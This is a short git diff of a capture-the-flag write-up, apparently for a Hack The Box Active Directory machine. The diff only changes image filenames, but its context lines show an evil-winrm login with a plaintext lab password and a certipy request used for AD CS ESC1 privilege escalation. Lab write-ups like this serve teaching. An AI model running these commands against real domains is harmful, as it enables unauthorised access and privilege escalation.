@@ -268,7 +268,7 @@ evil-winrm -i 10.129.229.56 -u 'svc_ldap' -p 'lDaP_1n_th3_cle4r!'
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image.png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (1).png" alt=""><figcaption></figcaption></figure>
 
 ### AD CS ESC1 privilege escalation
 
@@ -304,7 +304,7 @@ certipy req -u svc_ldap@authority.htb -p 'lDaP_1n_th3_cle4r!' -dc-ip 10.129.229.
 
 The request fails with `CERTSRV_E_TEMPLATE_DENIED`.
 
-<figure><img src="../../.gitbook/assets/image (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 `svc_ldap` can create up to ten computer accounts. Confirm the machine-account quota, then create a computer account:
 
